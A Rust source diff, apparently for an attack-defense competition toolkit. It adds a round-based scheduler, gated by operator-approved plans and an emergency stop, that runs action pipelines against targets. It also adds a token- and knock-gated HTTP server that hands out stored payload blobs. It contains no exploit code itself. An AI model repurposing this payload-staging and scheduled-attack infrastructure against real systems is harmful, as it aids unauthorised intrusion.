+    /// 调度 tick 单步（线程每 tick 调一次；测试直接同步调）。闸链：estop /
+    /// 赛后 → 暂停投影返回；随后按型判定发车点。
+    pub fn sched_tick(self: &Arc<Self>) {
+        if self.estop.load(Ordering::SeqCst) {
+            *self.sched_pause.lock() = "急停冻结——调度暂停（release 恢复）".to_string();
+            return;
+        }
+        if let Err(e) = self.ensure_match_live() {
+            *self.sched_pause.lock() = format!("赛后边界——调度暂停（{e}）");
+            return;
+        }
+        let schedules = match self.load_schedules_cached() {
+            Ok(l) => l,
+            Err(e) => {
+                *self.sched_pause.lock() = format!("调度表装载失败——调度暂停: {e}");
+                return;
+            }
+        };
+        *self.sched_pause.lock() = String::new();
+        let now = now_ms();
+
+        // 事件型出队（到点项；入队时已验 enabled/目标覆盖/冷却——出队再验
+        // enabled 防窗口期禁用后仍发）。
+        let due_events: Vec<String> = {
+            let mut queue = self.sched_pending.lock();
+            let due: Vec<String> = queue
+                .iter()
+                .filter(|(_, due_ms)| now >= **due_ms)
+                .map(|(id, _)| id.clone())
+                .collect();
+            for id in &due {
+                queue.remove(id);
+            }
+            due
+        };
+        for sched_id in due_events {
+            let mut hit = None;
+            for s in &schedules {
+                if s.sched_id == sched_id && s.enabled && s.kind == sched_kind::EVENT_RESET {
+                    hit = Some(s.clone());
+                    break;
+                }
+            }
+            if let Some(s) = hit {
+                let plan = match self.sched_plan_gate(&s) {
+                    Ok(p) => Some(p),
+                    Err(e) => {
+                        self.sched_record_failure(&s, None, None, e);
+                        continue;
+                    }
+                };
+                self.sched_fire(&s, None, plan);
+            }
+        }
+
+        // 时间型发车点判定。轮次锚定的档案锚点整 tick 只解析一次（存在启用
+        // 轮次调度才解析）——档案缺席/未声明轮次 = 挂起注记 + 本 tick 跳过
+        // 轮次臂（interval/事件臂不受影响；档案是数据文件，补齐后下 tick 自愈）。
+        type RoundCtx = Result<(u64, u64, Option<crate::profile::MaintenanceWindow>), String>;
+        let round_ctx: Option<RoundCtx> = if schedules
+            .iter()
+            .any(|s| s.enabled && s.kind == sched_kind::ROUND)
+        {
+            Some((|| {
+                let cfg = self.require_config_dir()?;
+                let profile = ProfileRegistry::new(cfg).resolve(None)?;
+                let anchor = profile.round.ok_or_else(|| {
+                    "轮次锚定调度在册但档案未声明 scoring.round——调度挂起".to_string()
+                })?;
+                Ok((anchor.start_ms, anchor.duration_secs, profile.maintenance))
+            })())
+        } else {
+            None
+        };
+        for s in &schedules {
+            if !s.enabled {
+                continue;
+            }
+            match s.kind.as_str() {
+                sched_kind::ROUND => {
+                    let Some(ctx) = round_ctx.as_ref() else {
+                        continue;
+                    };
+                    let (start_ms, dur_secs, maint) = match ctx {
+                        Ok(t) => (t.0, t.1, t.2.clone()),
+                        Err(e) => {
+                            self.sched_pause_note_set(e);
+                            continue;
+                        }
+                    };
+                    // 锚点形参（current_round/fire_offset_secs 消费——轮次
+                    // 数学单一真相源在 profile）。
+                    let anchor = crate::profile::RoundAnchor {
+                        start_ms,
+                        duration_secs: dur_secs,
+                        raw_start: String::new(),
+                        raw_duration: String::new(),
+                    };
+                    let Some(round) = anchor.current_round(now) else {
+                        continue; // 未开赛
+                    };
+                    let last = s.last_round_fired.unwrap_or(0);
+                    if last >= round {
+                        continue; // 本轮已发
+                    }
+                    // 维护窗口避让（fire_offset_secs 不读 self——借锚点形参只为
+                    // 语义归属；无窗口原样透传）。
+                    let offset = anchor.fire_offset_secs(s.round_offset_secs, maint.as_ref());
+                    let fire_at = anchor.round_start_ms(round) + offset * 1000;
+                    if now < fire_at {
+                        continue; // 未到点
+                    }
+                    // 闸拒挂起（内存兜底——账本回写失败时同样不逐 tick 重判）。
+                    if self
+                        .sched_rearm
+                        .lock()
+                        .get(&s.sched_id)
+                        .is_some_and(|&t| now < t)
+                    {
+                        continue;
+                    }
+                    let plan = match self.sched_plan_gate(s) {
+                        Ok(p) => p,
+                        Err(e) => {
+                            self.sched_record_failure(
+                                s,
+                                Some(round),
+                                anchor.next_boundary_ms(now),
+                                e,
+                            );
+                            continue;
+                        }
+                    };
+                    // 跨轮跳过留痕（上次发车距今隔 ≥1 轮 = 中间轮错过不补）。
+                    if last > 0 && round - last > 1 {
+                        self.key_event(
+                            event_type::SCHED_MISSED,
+                            s.target_ids.first().map(|x| x.as_str()),
+                            serde_json::json!({
+                                "sched_id": &s.sched_id,
+                                "missed_rounds": (last + 1, round - 1),
+                                "resumed_at_round": round,
+                                "note": "停机/暂停跨轮——错过轮次跳过不补（事件可查）",
+                            }),
+                        );
+                    }
+                    self.sched_fire(s, Some(round), Some(plan));
+                }
+                sched_kind::INTERVAL => {
+                    // 装载即重臂：锚点 = max(装载/启用时刻, 上次发车)——历史
+                    // 欠账不补，进程内节奏稳定。
+                    let rearm = *self
+                        .sched_rearm
+                        .lock()
+                        .entry(s.sched_id.clone())
+                        .or_insert(now);
+                    let anchor = rearm.max(s.last_fired_ms.unwrap_or(0));
+                    if now < anchor + s.interval_secs * 1000 {
+                        continue;
+                    }
+                    let plan = match self.sched_plan_gate(s) {
+                        Ok(p) => p,
+                        Err(e) => {
+                            self.sched_record_failure(s, None, None, e);
+                            continue;
+                        }
+                    };
+                    self.sched_fire(s, None, Some(plan));
+                }
+                _ => {}
+            }
+        }
+    }
+
+    /// 发车点被计划闸拒的记账（不炸 tick）：**发车点一次性消费，成败同记**
+    /// ——与 sched_fire 同一套账本语义（last_* 照写 + last_result 留因 +
+    /// key_event 留痕），区别只在 ok=false。不消费发车点的话，拒绝会在
+    /// 后续每个 tick 重新判定（逐秒刷盘刷事件的风暴——操作员撤销计划而
+    /// 调度仍启用时必现）。
+    ///
+    /// `hold_until`：round 型传下轮起点（挂起到下轮）；其余传 None（内存
+    /// 重臂面 = 此刻——interval 锚点 / event 冷却都从这次尝试起算）。
+    fn sched_record_failure(
+        &self,
+        sched: &Schedule,
+        round: Option<u64>,
+        hold_until: Option<u64>,
+        error: String,
+    ) {
+        let result = serde_json::json!({ "ok": false, "error": error });
+        let now = now_ms();
+        if let Ok(cfg) = self.require_config_dir()
+            && let Ok(mut list) = ScheduleStore::load(cfg)
+        {
+            if let Some(s) = list.iter_mut().find(|s| s.sched_id == sched.sched_id) {
+                s.last_fired_ms = Some(now);
+                if let Some(r) = round {
+                    s.last_round_fired = Some(r);
+                }
+                s.last_result = Some(result.clone());
+            }
+            if let Err(e) = ScheduleStore::save(cfg, &list) {
+                self.startup_notes
+                    .lock()
+                    .push(format!("调度失败态回写失败（{}）: {e}", sched.sched_id));
+            }
+            *self.sched_cache.lock() = None;
+        }
+        // 内存面兜底（账本回写失败也不逐 tick 重试）。
+        self.sched_rearm
+            .lock()
+            .insert(sched.sched_id.clone(), hold_until.unwrap_or(now));
+        self.key_event(
+            event_type::SCHED_FIRE_FAILED,
+            sched.target_ids.first().map(|s| s.as_str()),
+            serde_json::json!({
+                "sched_id": &sched.sched_id,
+                "kind": &sched.kind,
+                "plan_id": &sched.plan_id,
+                "round": round,
+                "result": result,
+            }),
+        );
+    }
+
+    /// tick 挂起原因投影（轮次锚定缺档案等——schedule_list/status 可见）。
+    fn sched_pause_note_set(&self, note: &str) {
+        let mut pause = self.sched_pause.lock();
+        if pause.as_str() != note {
+            *pause = note.to_string();
+        }
+    }
+
+    /// probe 重置疑似钩子（事件触发入队——tick 出队统一过闸发车；目标
+    /// 覆盖 + 冷却窗在入队口验，防重复入队）。
+    pub fn sched_on_reset(&self, target_id: &str) {
+        let Ok(schedules) = self.load_schedules_cached() else {
+            return;
+        };
+        let now = now_ms();
+        let mut queue = self.sched_pending.lock();
+        for s in &schedules {
+            if !s.enabled || s.kind != sched_kind::EVENT_RESET {
+                continue;
+            }
+            if !s.target_ids.iter().any(|t| t == target_id) {
+                continue;
+            }
+            if queue.contains_key(&s.sched_id) {
+                continue; // 已在队
+            }
+            let cooled = match s.last_fired_ms {
+                Some(t) => now.saturating_sub(t) >= s.cooldown_secs * 1000,
+                None => true,
+            };
+            if !cooled {
+                continue;
+            }
+            queue.insert(s.sched_id.clone(), now);
+        }
+    }
+
+    // ---- 行动计划臂（plan_save/approve/revoke/list）----
+
+    /// 计划提案（plan_save 臂）：新计划恒 proposed；plan_id 缺席自动生成，
+    /// 显式给的必须不存在（修订 = 新计划重新批，不可原地改写已批凭证）。
+    pub fn plan_save(&self, mut plan: Plan) -> Result<serde_json::Value, String> {
+        if plan.plan_id.trim().is_empty() {
+            plan.plan_id = new_id("plan");
+        }
+        // 引擎管理字段先钉死再校验（status 词表校验要求在场——调用方只供
+        // title/note/cover/plan_id；schema/凭证态由引擎掌握）。
+        plan.schema_version = crate::model::PLAN_SCHEMA_VERSION;
+        plan.status = plan_status::PROPOSED.to_string();
+        plan.approved = None;
+        plan.revoked = None;
+        plan.created_ms = now_ms();
+        plan.validate()?;
+        let mut plans = self.load_plans_cached()?;
+        if plans.iter().any(|p| p.plan_id == plan.plan_id) {
+            return Err(format!(
+                "计划已存在: {}（修订 = 新建计划重新批准——换新 plan_id；批准/撤销走 plan_approve/plan_revoke）",
+                plan.plan_id
+            ));
+        }
+        plans.push(plan.clone());
+        self.save_plans(&plans)?;
+        Ok(serde_json::json!({ "saved": true, "plan": plan.project() }))
+    }
+
+    /// 计划批准（plan_approve 臂）：仅 proposed 可批；操作员署名必填留痕；
+    /// 覆盖面交集的旧 approved 计划自动撤（修订语义接管，留痕 superseded_by）。
+    pub fn plan_approve(&self, plan_id: &str, operator: &str) -> Result<serde_json::Value, String> {
+        if operator.trim().is_empty() {
+            return Err("operator 必填（批准留痕署名——免审凭证可追责）".to_string());
+        }
+        let mut plans = self.load_plans_cached()?;
+        let now = now_ms();
+        let mut superseded = Vec::new();
+        {
+            let plan = plans
+                .iter_mut()
+                .find(|p| p.plan_id == plan_id)
+                .ok_or_else(|| format!("计划不存在: {plan_id}"))?;
+            if plan.status != plan_status::PROPOSED {
+                return Err(format!(
+                    "仅 proposed 可批准（当前 status={}）——revoked/invalid 是终态（修订走新计划）",
+                    plan.status
+                ));
+            }
+            plan.status = plan_status::APPROVED.to_string();
+            plan.approved = Some(serde_json::json!({ "at_ms": now, "operator": operator.trim() }));
+            plan.updated_ms = Some(now);
+            let cover: Vec<String> = plan.cover.clone();
+            let pid = plan.plan_id.clone();
+            for other in plans.iter_mut() {
+                if other.plan_id == pid || other.status != plan_status::APPROVED {
+                    continue;
+                }
+                if other.cover.iter().any(|c| cover.contains(c)) {
+                    other.status = plan_status::REVOKED.to_string();
+                    other.revoked = Some(serde_json::json!({
+                        "at_ms": now,
+                        "reason": "被新批准计划覆盖（修订接管）",
+                        "superseded_by": &pid,
+                    }));
+                    other.updated_ms = Some(now);
+                    superseded.push(other.plan_id.clone());
+                }
+            }
+        }
+        self.save_plans(&plans)?;
+        self.key_event(
+            event_type::PLAN_CHANGED,
+            None,
+            serde_json::json!({
+                "plan_id": plan_id,
+                "action": "approved",
+                "operator": operator.trim(),
+                "superseded": superseded,
+            }),
+        );
+        let plan = plans
+            .iter()
+            .find(|p| p.plan_id == plan_id)
+            .map(|p| p.project())
+            .unwrap_or(serde_json::Value::Null);
+        Ok(serde_json::json!({ "plan": plan, "superseded": superseded }))
+    }
+
+    /// 计划撤销（plan_revoke 臂）：proposed/approved 可撤；理由必填留痕。
+    pub fn plan_revoke(&self, plan_id: &str, reason: &str) -> Result<serde_json::Value, String> {
+        if reason.trim().is_empty() {
+            return Err("reason 必填（撤销留痕——免审凭证废止必须可追溯）".to_string());
+        }
+        let mut plans = self.load_plans_cached()?;
+        let now = now_ms();
+        let plan = plans
+            .iter_mut()
+            .find(|p| p.plan_id == plan_id)
+            .ok_or_else(|| format!("计划不存在: {plan_id}"))?;
+        if plan.status != plan_status::PROPOSED && plan.status != plan_status::APPROVED {
+            return Err(format!(
+                "仅 proposed/approved 可撤（当前 status={}）",
+                plan.status
+            ));
+        }
+        plan.status = plan_status::REVOKED.to_string();
+        plan.revoked = Some(serde_json::json!({ "at_ms": now, "reason": reason.trim() }));
+        plan.updated_ms = Some(now);
+        let proj = plan.project();
+        self.save_plans(&plans)?;
+        self.key_event(
+            event_type::PLAN_CHANGED,
+            None,
+            serde_json::json!({ "plan_id": plan_id, "action": "revoked", "reason": reason.trim() }),
+        );
+        Ok(serde_json::json!({ "plan": proj }))
+    }
+
+    /// 计划清单（plan_list 臂；可选 status 过滤）。
+    pub fn plan_list(&self, status: Option<&str>) -> Result<serde_json::Value, String> {
+        if let Some(s) = status
+            && !plan_status::ALL.contains(&s)
+        {
+            return Err(format!(
+                "status 过滤值非法: {s}（允许 {}）",
+                plan_status::ALL.join("|")
+            ));
+        }
+        let plans = self.load_plans_cached()?;
+        let items: Vec<_> = plans
+            .iter()
+            .filter(|p| status.is_none_or(|s| p.status == s))
+            .map(|p| p.project())
+            .collect();
+        let count = items.len();
+        Ok(serde_json::json!({ "count": count, "items": items }))
+    }
+
+    /// 赛后归档失效（dataset_archive 调用）：全部计划置 invalid + 全部启用
+    /// 调度禁用（计划是调度发车的凭证——凭证失效调度必须同步停臂）。
+    pub fn plans_invalidate_all(&self) {
+        if self.require_config_dir().is_err() {
+            return;
+        }
+        let now = now_ms();
+        if let Ok(mut plans) = self.load_plans_cached() {
+            let mut n = 0usize;
+            for p in plans.iter_mut() {
+                if p.status != plan_status::INVALID {
+                    p.status = plan_status::INVALID.to_string();
+                    p.revoked = Some(serde_json::json!({
+                        "at_ms": now,
+                        "reason": "数据集归档——赛后计划整体失效",
+                    }));
+                    p.updated_ms = Some(now);
+                    n += 1;
+                }
+            }
+            if n > 0 {
+                if let Err(e) = self.save_plans(&plans) {
+                    self.startup_notes
+                        .lock()
+                        .push(format!("赛后计划失效回写失败: {e}"));
+                }
+                self.key_event(
+                    event_type::PLAN_CHANGED,
+                    None,
+                    serde_json::json!({ "action": "archived_invalid", "count": n }),
+                );
+            }
+        }
+        if let Ok(mut scheds) = self.load_schedules_cached() {
+            let mut n = 0usize;
+            for s in scheds.iter_mut() {
+                if s.enabled {
+                    s.enabled = false;
+                    n += 1;
+                }
+            }
+            if n > 0
+                && let Err(e) = self.save_schedules(&scheds)
+            {
+                self.startup_notes
+                    .lock()
+                    .push(format!("赛后调度禁用回写失败: {e}"));
+            }
+        }
+    }
+
+    // ---- 调度臂（schedule_save/enable/disable/remove/list/run_now）----
+
+    /// 调度保存（schedule_save 臂）：保存即校验非法拒存；enabled 恒 false
+    ///（启用走 schedule_enable 计划批准闸）；启用中的调度不可覆盖改（先禁）。
+    pub fn schedule_save(&self, mut sched: Schedule) -> Result<serde_json::Value, String> {
+        // schema 由引擎钉死（调用方只供业务字段——校验词表要求在场）。
+        sched.schema_version = crate::model::SCHED_SCHEMA_VERSION;
+        sched.validate()?;
+        let mut list = self.load_schedules_cached()?;
+        if let Some(old) = list.iter_mut().find(|s| s.sched_id == sched.sched_id) {
+            if old.enabled {
+                return Err(format!(
+                    "调度 {} 在启用中——先 schedule_disable 再改（运行态改写会撕裂发车记账）",
+                    sched.sched_id
+                ));
+            }
+            // 编辑保留运行态（last_* 是发车记账——草稿改写不丢史）。
+            let last_fired_ms = old.last_fired_ms;
+            let last_round_fired = old.last_round_fired;
+            let last_result = old.last_result.clone();
+            *old = sched.clone();
+            old.last_fired_ms = last_fired_ms;
+            old.last_round_fired = last_round_fired;
+            old.last_result = last_result;
+        } else {
+            list.push(sched.clone());
+        }
+        self.save_schedules(&list)?;
+        // 改写 = 重臂面归零（草稿态才可改——启用走 schedule_enable 重置锚点；
+        // 清掉旧 kind 遗留的闸拒挂起/锚点）。
+        self.sched_rearm.lock().remove(&sched.sched_id);
+        Ok(serde_json::json!({ "saved": true, "schedule": sched.project() }))
+    }
+
+    /// 调度启用（schedule_enable 臂）：计划批准闸（approved 且 cover 含本
+    /// 调度）+ 契约在场预检；interval 重臂锚点 = 此刻。
+    pub fn schedule_enable(&self, sched_id: &str) -> Result<serde_json::Value, String> {
+        let mut list = self.load_schedules_cached()?;
+        let sched = list
+            .iter()
+            .find(|s| s.sched_id == sched_id)
+            .ok_or_else(|| format!("调度不存在: {sched_id}"))?
+            .clone();
+        if sched.enabled {
+            return Ok(serde_json::json!({
+                "schedule": sched.project(),
+                "note": "已在启用中（幂等）",
+            }));
+        }
+        self.sched_plan_gate(&sched)?;
+        // 契约在场预检（fail 早于第一次发车——pipe_run 前置臂仍会全查）。
+        {
+            let (pipes, _) = self.load_pipes()?;
+            if !pipes.iter().any(|p| p.pipe_id == sched.pipe_id) {
+                return Err(format!(
+                    "契约不存在: {}（pipe_list 查看在场清单——调度启用前置预检）",
+                    sched.pipe_id
+                ));
+            }
+        }
+        if let Some(s) = list.iter_mut().find(|s| s.sched_id == sched_id) {
+            s.enabled = true;
+        }
+        self.save_schedules(&list)?;
+        self.sched_rearm
+            .lock()
+            .insert(sched_id.to_string(), now_ms());
+        self.sched_pending.lock().remove(sched_id);
+        self.key_event(
+            event_type::SCHED_CHANGED,
+            sched.target_ids.first().map(|s| s.as_str()),
+            serde_json::json!({ "sched_id": sched_id, "action": "enabled", "plan_id": &sched.plan_id }),
+        );
+        let sched = list
+            .iter()
+            .find(|s| s.sched_id == sched_id)
+            .map(|s| s.project())
+            .unwrap_or(serde_json::Value::Null);
+        Ok(serde_json::json!({ "schedule": sched }))
+    }
+
+    /// 调度禁用（schedule_disable 臂）。
+    pub fn schedule_disable(&self, sched_id: &str) -> Result<serde_json::Value, String> {
+        let mut list = self.load_schedules_cached()?;
+        let sched = list
+            .iter()
+            .find(|s| s.sched_id == sched_id)
+            .ok_or_else(|| format!("调度不存在: {sched_id}"))?
+            .clone();
+        if !sched.enabled {
+            return Ok(serde_json::json!({
+                "schedule": sched.project(),
+                "note": "已在禁用中（幂等）",
+            }));
+        }
+        if let Some(s) = list.iter_mut().find(|s| s.sched_id == sched_id) {
+            s.enabled = false;
+        }
+        self.save_schedules(&list)?;
+        self.sched_pending.lock().remove(sched_id);
+        self.key_event(
+            event_type::SCHED_CHANGED,
+            sched.target_ids.first().map(|s| s.as_str()),
+            serde_json::json!({ "sched_id": sched_id, "action": "disabled" }),
+        );
+        let sched = list
+            .iter()
+            .find(|s| s.sched_id == sched_id)
+            .map(|s| s.project())
+            .unwrap_or(serde_json::Value::Null);
+        Ok(serde_json::json!({ "schedule": sched }))
+    }
+
+    /// 调度移除（schedule_remove 臂）：启用中诚实拒（先禁用再移除）。
+    pub fn schedule_remove(&self, sched_id: &str) -> Result<serde_json::Value, String> {
+        let mut list = self.load_schedules_cached()?;
+        let idx = list
+            .iter()
+            .position(|s| s.sched_id == sched_id)
+            .ok_or_else(|| format!("调度不存在: {sched_id}"))?;
+        if list[idx].enabled {
+            return Err(format!(
+                "调度 {} 在启用中——先 schedule_disable 再移除",
+                sched_id
+            ));
+        }
+        list.remove(idx);
+        self.save_schedules(&list)?;
+        self.sched_pending.lock().remove(sched_id);
+        self.sched_rearm.lock().remove(sched_id);
+        Ok(serde_json::json!({ "removed": true, "sched_id": sched_id }))
+    }
+
+    /// 调度详情（schedule_get 臂）：**全量记录**（数据文件原形——可编辑业务
+    /// 字段 + 引擎回写运行态 last_* 原样在场）。列表投影是行级（无目标清单/
+    /// 偏移/变量），编辑面预填与发车前核对走本臂；schedule_save 重存时
+    /// last_* 以盘上为准（入参带来的不采信）。
+    pub fn schedule_get(&self, sched_id: &str) -> Result<serde_json::Value, String> {
+        let sched = self
+            .load_schedules_cached()?
+            .into_iter()
+            .find(|s| s.sched_id == sched_id)
+            .ok_or_else(|| format!("调度不存在: {sched_id}"))?;
+        serde_json::to_value(&sched).map_err(|e| format!("调度投影失败: {e}"))
+    }
+
+    /// 调度清单（schedule_list 臂）：行投影 + 调度器状态段（暂停原因投影）。
+    pub fn schedule_list(&self) -> Result<serde_json::Value, String> {
+        let list = self.load_schedules_cached()?;
+        let enabled = list.iter().filter(|s| s.enabled).count();
+        let pause = self.sched_pause.lock().clone();
+        let items: Vec<_> = list.iter().map(|s| s.project()).collect();
+        let count = items.len();
+        Ok(serde_json::json!({
+            "count": count,
+            "enabled": enabled,
+            "scheduler": {
+                "pause": pause,
+                "tick_ms": self.sched_tick_ms.load(Ordering::SeqCst),
+            },
+            "items": items,
+        }))
+    }
+
+    /// 调度器状态投影（status 聚合面消费——装载失败不炸 status，计数归零）。
+    pub fn scheduler_projection(&self) -> serde_json::Value {
+        let (enabled, total) = match self.load_schedules_cached() {
+            Ok(l) => (l.iter().filter(|s| s.enabled).count(), l.len()),
+            Err(_) => (0, 0),
+        };
+        serde_json::json!({
+            "pause": self.sched_pause.lock().clone(),
+            "enabled_schedules": enabled,
+            "total_schedules": total,
+            "tick_ms": self.sched_tick_ms.load(Ordering::SeqCst),
+        })
+    }
+
+    /// 手动立即发车（schedule_run_now 臂）：操作员意志本身即授权（不走计
+    /// 划闸；超计划动作照走逐发审批的原则不变——工具调用路径宿主管线照
+    /// 过）；不占轮次标记/发车记账（手动执行与自动发车分开记账）。
+    pub fn schedule_run_now(self: &Arc<Self>, sched_id: &str) -> Result<serde_json::Value, String> {
+        let sched = self
+            .load_schedules_cached()?
+            .into_iter()
+            .find(|s| s.sched_id == sched_id)
+            .ok_or_else(|| format!("调度不存在: {sched_id}"))?;
+        let r = self.pipe_run(
+            &sched.pipe_id,
+            &sched.target_ids,
+            &sched.entry_ids,
+            sched.entry_id.as_deref(),
+            sched.cmd.as_deref(),
+            sched.timeout_secs,
+            &sched.vars,
+        )?;
+        Ok(r)
+    }
+
+    // -----------------------------------------------------------------------
+    // 载荷分发服务 + knocker（批次 D——supervisor 线程 + 最小 HTTP：
+    // std TcpListener 零新增链路依赖；内容寻址 blob + token/knock 双闸）
+    // -----------------------------------------------------------------------
+
+    /// 分发服务状态读取（mtime 缓存——supervisor tick 高频；缺席 = None）。
+    fn payload_state_cached(&self) -> Result<Option<crate::model::PayloadServerState>, String> {
+        let p = self.require_data_dir()?;
+        let path = p.payload_server_file();
+        if !path.is_file() {
+            return Ok(None);
+        }
+        let mt = std::fs::metadata(&path)
+            .and_then(|m| m.modified())
+            .map_err(|e| format!("分发服务状态 mtime 读取失败: {e}"))?;
+        {
+            let cache = self.payload_state_cache.lock();
+            if let Some((t, s)) = cache.as_ref()
+                && *t == mt
+            {
+                return Ok(Some(s.clone()));
+            }
+        }
+        let s = crate::store::PayloadServerStore::load(&path)?
+            .ok_or_else(|| "分发服务状态文件消失（读-写竞态）——下个周期重试".to_string())?;
+        *self.payload_state_cache.lock() = Some((mt, s.clone()));
+        Ok(Some(s))
+    }
+
+    /// 分发服务 supervisor tick（gouchen-payload 线程周期 + 测试同步调）：
+    /// 欲态 = 状态文件 enabled 且非急停；estop 即刻解绑（状态保持，release
+    /// 后下个周期复原）；bind 失败一次性注记（status/bind_err 可见，下周期
+    /// 重试）；在位时 accept 泵——每连接串行处理（载荷拉取短平快，并发帽
+    /// 不做，诚实边界）。
+    pub fn payload_server_tick(self: &Arc<Self>) {
+        let estop = self.estop.load(Ordering::SeqCst);
+        let desired: Option<u16> = if estop {
+            None
+        } else {
+            match self.payload_state_cached() {
+                Ok(s) if s.as_ref().is_some_and(|s| s.enabled) => {
+                    Some(s.unwrap_or_else(|| unreachable!()).port)
+                }
+                Ok(_) => None,
+                Err(e) => {
+                    let mut err = self.payload_bind_err.lock();
+                    if err.as_deref() != Some(e.as_str()) {
+                        *err = Some(e.clone());
+                        self.startup_notes
+                            .lock()
+                            .push(format!("载荷分发状态读取失败: {e}"));
+                    }
+                    None
+                }
+            }
+        };
+        let mut guard = self.payload_listener.lock();
+        let current = guard
+            .as_ref()
+            .and_then(|l| l.local_addr().ok())
+            .map(|a| a.port());
+        // 期望口 0（系统临时口）已绑定即满足——拿实际口比对 desired(0) 会
+        // 永不相等，导致每 tick 拆旧监听重绑新口（客户端间歇拒绝）。
+        let satisfied = match (desired, current) {
+            (Some(want), Some(have)) => want == 0 || want == have,
+            _ => false,
+        };
+        if !satisfied {
+            match desired {
+                Some(port) => {
+                    *guard = None;
+                    match std::net::TcpListener::bind(("0.0.0.0", port)) {
+                        Ok(l) => {
+                            let _ = l.set_nonblocking(true);
+                            *guard = Some(l);
+                            self.payload_bind_err.lock().take();
+                            self.key_event(
+                                crate::model::event_type::PAYLOAD_SERVER,
+                                None,
+                                serde_json::json!({ "action": "listening", "port": port }),
+                            );
+                        }
+                        Err(e) => {
+                            let msg = format!("bind 0.0.0.0:{port} 失败: {e}");
+                            let mut err = self.payload_bind_err.lock();
+                            if err.as_deref() != Some(msg.as_str()) {
+                                *err = Some(msg.clone());
+                                self.startup_notes
+                                    .lock()
+                                    .push(format!("载荷分发监听失败（下周期重试）: {msg}"));
+                            }
+                        }
+                    }
+                }
+                None => {
+                    *guard = None;
+                    self.key_event(
+                        crate::model::event_type::PAYLOAD_SERVER,
+                        None,
+                        serde_json::json!({ "action": if estop { "estop_unbound" } else { "stopped" } }),
+                    );
+                }
+            }
+        }
+        if let Some(l) = guard.as_ref() {
+            // WouldBlock = 队列空（非阻塞监听）；其他错误下周期再见。
+            while let Ok((stream, peer)) = l.accept() {
+                self.payload_handle_conn(stream, peer.ip());
+            }
+        }
+    }
+
+    /// 单连接处理（GET /k/<knock_token> 敲门 / GET /p/<sha256>?t=<token>
+    /// 拉取；最小 HTTP 解析——请求头 8KB 帽；错误面统一短语不区分原因
+    /// 细节：token 失败与窗口缺失同回 403，不给探测者信息差）。
+    fn payload_handle_conn(&self, mut stream: std::net::TcpStream, peer: std::net::IpAddr) {
+        use std::io::Read as _;
+        let _ = stream.set_read_timeout(Some(std::time::Duration::from_secs(5)));
+        let _ = stream.set_write_timeout(Some(std::time::Duration::from_secs(5)));
+        let mut buf = Vec::with_capacity(512);
+        let mut chunk = [0u8; 1024];
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(5);
+        loop {
+            match stream.read(&mut chunk) {
+                Ok(0) => break,
+                Ok(n) => {
+                    buf.extend_from_slice(&chunk[..n]);
+                    if buf.windows(4).any(|w| w == b"\r\n\r\n") || buf.len() > 8192 {
+                        break;
+                    }
+                }
+                // 非阻塞流（Windows 下 accept 出的 socket 继承监听口的非阻塞
+                // 态）：数据未达是常态不是终态——等满读超时窗再放弃，否则
+                // accept 早于数据到达一拍就把请求读成空 → 恒 405。
+                Err(e) if e.kind() == std::io::ErrorKind::WouldBlock => {
+                    if std::time::Instant::now() >= deadline {
+                        break;
+                    }
+                    std::thread::sleep(std::time::Duration::from_millis(5));
+                }
+                Err(_) => break,
+            }
+        }
+        let head = String::from_utf8_lossy(&buf);
+        let line = head.lines().next().unwrap_or("");
+        let mut parts = line.split_whitespace();
+        let method = parts.next().unwrap_or("");
+        let target = parts.next().unwrap_or("");
+        if method != "GET" {
+            Self::http_respond(&mut stream, 405, "method not allowed", b"");
+            return;
+        }
+        let (path, query) = target.split_once('?').unwrap_or((target, ""));
+        let q_token = query
+            .split('&')
+            .find_map(|kv| kv.strip_prefix("t="))
+            .unwrap_or("");
+        if let Some(knock) = path.strip_prefix("/k/") {
+            self.payload_handle_knock(&mut stream, peer, knock);
+        } else if let Some(sha) = path.strip_prefix("/p/") {
+            self.payload_handle_pull(&mut stream, peer, sha, q_token);
+        } else {
+            Self::http_respond(&mut stream, 404, "not found", b"");
+        }
+    }
+
+    /// 敲门臂：token 常量比较命中 → 源 IP 开窗（PAYLOAD_KNOCK_WINDOW_SECS；
+    /// 窗口进程内存态——重启后需重新敲门，诚实边界）。
+    fn payload_handle_knock(
+        &self,
+        stream: &mut std::net::TcpStream,
+        peer: std::net::IpAddr,
+        knock: &str,
+    ) {
+        let ok = self
+            .payload_state_cached()
+            .ok()
+            .flatten()
+            .is_some_and(|s| s.enabled && Self::ct_eq(knock, &s.knock_token));
+        if !ok {
+            Self::http_respond(stream, 403, "forbidden", b"");
+            return;
+        }
+        self.knock_windows.lock().insert(
+            peer,
+            now_ms() + crate::model::PAYLOAD_KNOCK_WINDOW_SECS * 1000,
+        );
+        self.key_event(
+            crate::model::event_type::PAYLOAD_KNOCK,
+            None,
+            serde_json::json!({ "peer": peer.to_string() }),
+        );
+        Self::http_respond(stream, 200, "ok", b"knock accepted\n");
+    }
+
+    /// 拉取臂：token 常量比较 + 敲门窗口双闸（失败同 403）；sha 只放行
+    /// 64 位小写十六进制（文件名即路径——拼接不可能）；命中留痕（peer +
+    /// 短哈希 + 体积，不含内容）。
+    fn payload_handle_pull(
+        &self,
+        stream: &mut std::net::TcpStream,
+        peer: std::net::IpAddr,
+        sha: &str,
+        token: &str,
+    ) {
+        let state_ok = self
+            .payload_state_cached()
+            .ok()
+            .flatten()
+            .is_some_and(|s| s.enabled && Self::ct_eq(token, &s.token));
+        let window_ok = self
+            .knock_windows
+            .lock()
+            .get(&peer)
+            .is_some_and(|exp| *exp > now_ms());
+        let sha_ok = sha.len() == 64
+            && sha
+                .bytes()
+                .all(|b| b.is_ascii_digit() || (b'a'..=b'f').contains(&b));
+        if !state_ok || !window_ok {
+            Self::http_respond(stream, 403, "forbidden", b"");
+            return;
+        }
+        if !sha_ok {
+            Self::http_respond(stream, 404, "not found", b"");
+            return;
+        }
+        let Ok(p) = self.require_data_dir() else {
+            Self::http_respond(stream, 404, "not found", b"");
+            return;
+        };
+        match std::fs::read(p.payload_blob_file(sha)) {
+            Ok(blob) => {
+                self.key_event(
+                    crate::model::event_type::PAYLOAD_PULLED,
+                    None,
+                    serde_json::json!({
+                        "peer": peer.to_string(),
+                        "sha16": &sha[..16],
+                        "size": blob.len(),
+                    }),
+                );
+                Self::http_respond_bytes(stream, 200, "ok", "application/octet-stream", &blob);
+            }
+            Err(_) => Self::http_respond(stream, 404, "not found", b""),
+        }
+    }
+
+    /// 最小 HTTP 响应（reason 短语 + Content-Length + 短 body）。
